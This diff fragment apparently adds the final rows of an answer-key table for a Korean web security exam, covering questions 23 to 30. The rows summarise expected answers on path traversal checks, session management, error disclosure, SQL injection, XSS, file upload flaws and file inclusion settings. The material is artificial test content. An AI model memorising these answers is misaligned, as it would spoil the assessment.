+<tr><td class="c"><a href="#q23">23</a></td><td>서술</td><td>실제 경로로 바꾼 뒤 기준 디렉터리 안인지 검사 / 정규화 전 문자열 검사·범위 검사 부재</td></tr>
+<tr><td class="c"><a href="#q24">24</a></td><td>서술</td><td>생성(난수) · 전달(쿠키, Secure·HttpOnly·SameSite) · 갱신(로그인 시 재발급) · 만료(유휴·로그아웃 폐기)</td></tr>
+<tr><td class="c"><a href="#q25">25</a></td><td>서술</td><td>DBMS·구조·버전 노출 / web.xml error-page, display_errors=Off·log_errors=On</td></tr>
+<tr><td class="c"><a href="#q26">26</a></td><td>실무</td><td>SQL 인젝션(2·3), 경로 조작(4), 반사형 XSS(5), 명령 실행(7) / 크기 차이=조건 평가 / 본문은 로그에 없음</td></tr>
+<tr><td class="c"><a href="#q27">27</a></td><td>실무</td><td>3~5행 SQL 인젝션, 8~9행 저장형 XSS, 10행 반사형 XSS → Prepared Statement, c:out, 숫자 검증</td></tr>
+<tr><td class="c"><a href="#q28">28</a></td><td>실무</td><td>Content-Type은 클라이언트 값 / 원래 이름 그대로·웹 루트 안 저장 / 허용 목록·웹 루트 밖·난수 이름·실행 권한 제거</td></tr>
+<tr><td class="c"><a href="#q29">29</a></td><td>실무</td><td>세션 고정, 쿠키 속성 누락, URL 세션 ID, 불충분한 세션 만료</td></tr>
+<tr><td class="c"><a href="#q30">30</a></td><td>실무</td><td>(가) 성공 (나) 성공 (다) 실패 / 키 허용 목록 include, allow_url_include=Off, open_basedir</td></tr>
+</tbody>
+</table>
+</div>
+
+</body>
+</html>
